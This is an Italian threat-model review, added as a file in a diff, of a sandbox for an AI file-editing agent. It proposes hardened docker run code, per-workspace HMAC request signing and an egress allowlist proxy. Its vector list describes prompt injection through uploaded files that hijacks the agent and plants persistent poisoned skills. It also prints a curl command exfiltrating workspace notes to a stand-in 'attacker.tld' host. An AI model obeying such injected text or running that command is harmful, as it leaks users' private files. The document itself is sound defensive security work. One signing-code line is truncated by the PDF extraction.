@@ -1,0 +1,266 @@
+# Q17 — Modello di minaccia della sandbox
+Fonte: docs/reviews/2026-12-11-senior-analisi-codice.pdf (estratto testuale UTF-8, non modificato).
+Nota: il testo viene da un PDF; l'indentazione del codice può essere imperfetta. Il PDF è la fonte.
+------------------------------------------------------------------------
+
+Response: Blocco F — Sicurezza, osservabilità e chiusura (Q17–Q18)
+
+Q17 — Modello di minaccia della sandbox
+
+Verdetto onesto prima delle contromisure
+
+Non esporre la modalità supervisor (root + internet + docker.sock) a utenti non fidati. Anche irrobustendola al massimo, un container
+Linux condiviso sullo stesso kernel dell'host con accesso a internet e installazione di pacchetti arbitrari è una superficie di attacco adatta a te
+(amministratore/proprietario del server) o a familiari fidati con file-editor disabilitato di default, mai a multi-tenant ostili. Il rischio
+realistico nel tuo caso d'uso (1–5 utenti fidati) non è l'utente malevolo, ma l'utente fidato che carica un PDF/documento/file esterno
+contenente una prompt injection che dirotta file-editor e usa bash per esfiltrare il workspace o attaccare la rete locale (LAN / Tailnet).
+
+
+1. Modello di minaccia
+
+Asset da proteggere
+
+       Host mate e tutti gli altri servizi sul server (raggiungibili se si compromette /var/run/docker.sock o se il container può fare egress verso
+       la LAN/Tailnet).
+
+       Credenziali del provider LLM (OPENCODE_API_KEY in .env, pi-home/auth.json), BETTER_AUTH_SECRET, DB SQLite app.db (tutti nel
+       volume ./data, fuori da ./data/workspaces, quindi protetti finché non c'è container escape o abuso di docker.sock).
+
+       I workspace degli altri utenti (./data/workspaces/<altro-userId>) e i file personali dell'utente stesso (notes/, out/, skills/).
+
+       La bolletta/quota API e le risorse CPU/disco dell'host.
+
+Attaccante realistico e vettori
+
+       Prompt injection via allegato o pagina letta: un file in inbox/ istruisce file-editor a eseguire curl -X POST
+       [https://attacker.tld](https://attacker.tld) --data-binary @/work/<u1>/file-editor/notes/... (possibile oggi perché
+       supervisor usa --network bridge e perfino sandbox in docker-compose.yml è agganciato alla rete egress).
+
+       Skill avvelenata (persistenza): file-editor ha skills: "readwrite"; una prompt injection in un file di inbox/ può scrivere una
+       nuova skills/helper/SKILL.md che resta attiva in tutte le chat future dell'utente.
+
+       Dipendenza npm/pip/apt malevola (supply chain): il modello installa un pacchetto typosquatted che esegue codice in
+       postinstall/setup.py, legge tutto /work/<u1>/file-editor ed esfiltra via rete.
+
+       Esfiltrazione e movimento laterale su LAN/Tailnet: con --network bridge il container agente può raggiungere l'IP privato dell'host
+       mate, router LAN e servizi esposti sulla rete domestica, non solo internet pubblico.
+
+       Abuso del token statico e di docker.sock: personal-os parla con supervisor e sandbox tramite un unico SANDBOX_TOKEN statico;
+       supervisor monta /var/run/docker.sock (equivalente a root sull'host): una compromissione di personal-os o una SSRF verso
+       supervisor:7100 con token statico può chiedere di montare path arbitrari o eseguire comandi in container di altri utenti.
+
+       Container escape: nei container pos-agent-* di supervisor/index.ts, il processo gira come root con tutte le capabilities di
+       default e --security-opt no-new-privileges:false — configurazione che lascia aperte intere classi di privilege escalation/escape
+       sul kernel Linux.
+
+2. Contromisure ordinate per rapporto costo/beneficio
+
+Priorità Contromisura                                    Rischio ridotto                  Costo       Impatto UX ("installo pandoc")
+
+1                Togliere egress da sandbox in docker-   Elimina il 90% dei casi in cui   Bassissimo  Migliora (niente attese di apt-get
+                 compose.yml + pre-costruire immagine    serve internet/root e chiude la  (5 min)     per ogni sessione)
+                 WITH_TOOLS=1 (pandoc, ffmpeg,           contraddizione reale nel
+                 imagemagick, python3-pil, python3-      compose
+
+                 pandas)
+
+                 Irrobustire docker run in
+
+                 supervisor/index.ts (--cap-drop         Chiude l'escape banale da                    Zero se usi utente non-root + pip/npm
+
+2                ALL, no-new-privileges:true, --user, root/capabilities nel container Basso (1 h) in workspace (e immagine ricca di
+
+                 rootfs limitato o non-root, --pids-limit agente                                      base)
+
+                 256, no-LAN egress)
+
+3                Proxy egress con allowlist di domini +  Ferma esfiltrazione verso host   Medio       Basso (funzionano deb.debian.org,
+                 blocco RFC1918/Tailscale CGNAT          arbitrari e movimento laterale   (mezza      pypi.org,
+                 (100.64.0.0/10) su rete Docker          sulla LAN/Tailnet                giornata)   files.pythonhosted.org,
+
+                 internal                                                                             registry.npmjs.org, github.com)
+
+4                Auth firmata per richiesta/workspace    Elimina il replay del token      Medio       Zero
+                 (HMAC-SHA256 con scadenza +             statico e confina supervisor     (mezza
+                                                         alle sole API Docker             giornata)
+                 binding cwd) + socket proxy per         necessarie
+                 Docker                                  (containers/exec)
+
+5                Gate per ruolo su toolbox.sandbox +     Blocca la persistenza da                     Minimo (le skill si editano dal pannello
+                 skills: "readonly" di default anche     prompt injection e impedisce a Basso (1 h)   UI dedicato)
+                 su file-editor                          utenti secondari di avere bash
+
+3. Consegne concrete
+
+(a) Comando docker run irrobustito per supervisor/index.ts
+
+Sostituisce il blocco ensureContainer attuale che usa root, --network bridge e no-new-privileges:false:
+
+// supervisor/index.ts — ensureContainer irrobustito
+const AGENT_UID = process.env.AGENT_UID ?? "1000";
+const AGENT_GID = process.env.AGENT_GID ?? "1000";
+// Rete `agent-isolated` è `internal: true` (nessuna uscita diretta);
+// l'unico accesso a internet (se abilitato) passa dal proxy allowlist `HTTP_PROXY`.
+const AGENT_NETWORK = process.env.AGENT_NETWORK ?? "pos-agent-net";
+
+
+const EGRESS_PROXY_URL = process.env.AGENT_EGRESS_PROXY?.trim() ?? "";
+
+async function ensureContainer(key: string): Promise<string> {
+   const name = containerName(key);
+   const hostPath = `${WORKSPACES}/${key}`;
+
+   // Doppia validazione contro path traversal prima di toccare Docker
+   if (!KEY_RE.test(key) || hostPath.includes("..")) {
+
+      throw new Error("Chiave workspace non valida");
+   }
+
+   if (!(await containerExists(name))) {
+      const proxyArgs = EGRESS_PROXY_URL
+         ?[
+                "-e", `HTTP_PROXY=${EGRESS_PROXY_URL}`,
+                "-e", `HTTPS_PROXY=${EGRESS_PROXY_URL}`,
+                "-e", "NO_PROXY=localhost,127.0.0.1",
+             ]
+         : [];
+
+      await withDocker(() =>
+         $`docker run -d \
+             --name ${name} \
+             --label ${LABEL} \
+             --label ${`pos.workspace=${key}`} \
+             --user ${`${AGENT_UID}:${AGENT_GID}`} \
+             --read-only \
+             --tmpfs /tmp:rw,noexec,nosuid,size=256m \
+             --tmpfs /var/tmp:rw,noexec,nosuid,size=128m \
+             --cap-drop ALL \
+             --security-opt no-new-privileges:true \
+             --memory ${MEMORY} \
+             --memory-swap ${MEMORY} \
+             --cpus ${CPUS} \
+             --pids-limit 256 \
+             --ulimit nofile=1024:1024 \
+             --ulimit fsize=104857600 \
+             --network ${AGENT_NETWORK} \
+             --mount ${`type=bind,source=${hostPath},target=/work/${key}`} \
+             -w ${`/work/${key}`} \
+             ${proxyArgs} \
+             ${IMAGE} \
+             sleep infinity`.quiet(),
+
+      );
+   } else if (!(await containerRunning(name))) {
+
+      await withDocker(() => $`docker start ${name}`.quiet());
+   }
+
+   lastUsed.set(key, Date.now());
+   return name;
+}
+
+(b) Policy di rete (egress allowlist senza nuovi servizi pesanti)
+
+       sandbox (officina condivisa): rimuovi - egress dal servizio sandbox in docker-compose.yml. Resta esclusivamente su sandbox-net
+       (internal: true): zero internet reale.
+
+       Container pos-agent-* (quando serve installare pacchetti): aggancia i container alla rete pos-agent-net (internal: true) e fai
+       girare un tiny forward proxy HTTP/CONNECT (40 righe in Bun o tinyproxy Alpine ~5 MB) connesso a pos-agent-net + egress che:
+
+           1. risolve il DNS e rifiuta sempre IP privati/locali (127.0.0.0/8, 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 169.254.0.0/16,
+               100.64.0.0/10 Tailscale, ::1, fc00::/7);
+
+           2. consente CONNECT / GET solo su domini in allowlist (pypi.org, files.pythonhosted.org, registry.npmjs.org,
+               deb.debian.org, security.debian.org, github.com, objects.githubusercontent.com);
+
+           3. logga ogni tentativo negato su stdout JSON (rilevamento immediato di tentativi di esfiltrazione da prompt injection).
+
+(c) Autenticazione firmata per-workspace / per-richiesta (sostituisce il token statico nudo)
+
+Invece di passare x-sandbox-token: <STATIC_TOKEN> (che conferisce accesso a tutti i workspace e a /reset), personal-os firma ogni
+richiesta con una chiave derivata per workspace (HKDF/HMAC(MASTER_SECRET, workspaceKey)), un timestamp (finestra 30 s anti-replay) e
+l'hash del body (cmd + cwd).
+
+// shared/src/sandboxAuth.ts (usato da server/src/core/sandbox/exec.ts e supervisor/index.ts)
+import { createHmac, timingSafeEqual } from "node:crypto";
+
+const MAX_CLOCK_SKEW_MS = 30_000;
+
+export function deriveWorkspaceKey(masterSecret: string, workspaceKey: string): Buffer {
+
+
+   return createHmac("sha256", masterSecret).update(`ws:${workspaceKey}`).digest();
+}
+
+export function signSandboxRequest(params: {
+   masterSecret: string;
+   method: string;
+   path: string;
+   workspaceKey: string;
+   bodyText: string;
+   timestampMs?: number;
+
+}): { timestamp: string; workspaceKey: string; signature: string } {
+   const timestamp = String(params.timestampMs ?? Date.now());
+   const wsKey = deriveWorkspaceKey(params.masterSecret, params.workspaceKey);
+   const bodyHash = createHmac("sha256", wsKey).update(params.bodyText).digest("hex");
+   const canonical = `${params.method.toUpperCase()}\n${params.path}\n${params.workspaceKey}\n${timestamp}\n${bodyHas
+   const signature = createHmac("sha256", wsKey).update(canonical).digest("hex");
+   return { timestamp, workspaceKey: params.workspaceKey, signature };
+
+}
+
+export function verifySandboxRequest(params: {
+   masterSecret: string;
+   method: string;
+   path: string;
+   workspaceKey: string;
+   bodyText: string;
+   timestampHeader: string | null;
+   signatureHeader: string | null;
+   nowMs?: number;
+
+}): { ok: true } | { ok: false; reason: string } {
+   if (!params.masterSecret || !params.timestampHeader || !params.signatureHeader) {
+      return { ok: false, reason: "missing_auth_headers" };
+   }
+   const ts = Number(params.timestampHeader);
+   const now = params.nowMs ?? Date.now();
+   if (!Number.isFinite(ts) || Math.abs(now - ts) > MAX_CLOCK_SKEW_MS) {
+      return { ok: false, reason: "expired_timestamp" };
+   }
+
+   const expected = signSandboxRequest({
+      masterSecret: params.masterSecret,
+      method: params.method,
+      path: params.path,
+      workspaceKey: params.workspaceKey,
+      bodyText: params.bodyText,
+      timestampMs: ts,
+
+   });
+
+   const a = Buffer.from(expected.signature, "hex");
+   const b = Buffer.from(params.signatureHeader, "hex");
+   if (a.length !== b.length || !timingSafeEqual(a, b)) {
+
+      return { ok: false, reason: "invalid_signature" };
+   }
+   return { ok: true };
+}
+
+Per l'accesso a /var/run/docker.sock: metti davanti al socket un proxy minimale (tecnativa/docker-socket-proxy con CONTAINERS=1,
+POST=1, EXEC=1, tutto il resto 0, oppure limita supervisor ad accettare solo IMAGE pinnata in env e mount esclusivamente sotto
+WORKSPACES_DIR verificato con realpath).
+
+(d) Come preservare l'esperienza "posso installare pandoc" senza aprire un buco di sicurezza
+
+    1. Immagine base ricca (WITH_TOOLS=1 di default) con pandoc, ffmpeg, imagemagick, poppler-utils (pdftotext), python3-pandas,
+       python3-pil, jq, zip/unzip già preinstallati. Copre >95% dei compiti di file-editor a zero internet e zero root.
+
+    2. Librerie Python/Node nel workspace senza root: pip install --target ./lib e npm install --prefix . funzionano già da
+       utente non-root con --read-only + --cap-drop ALL attraverso il proxy allowlist di cui sopra.
+
+    3. Se serve davvero un pacchetto di sistema (apt): non farlo fare all'agente autonomamente. Aggiungilo al sandbox/Dockerfile
+       (versionato e riproducibile) oppure usa un tool HITL sandbox_propose_package che chiede un tap di conferma all'utente prima che
+       supervisor installi il pacchetto — coerente col principio Propose & Commit del resto della piattaforma.
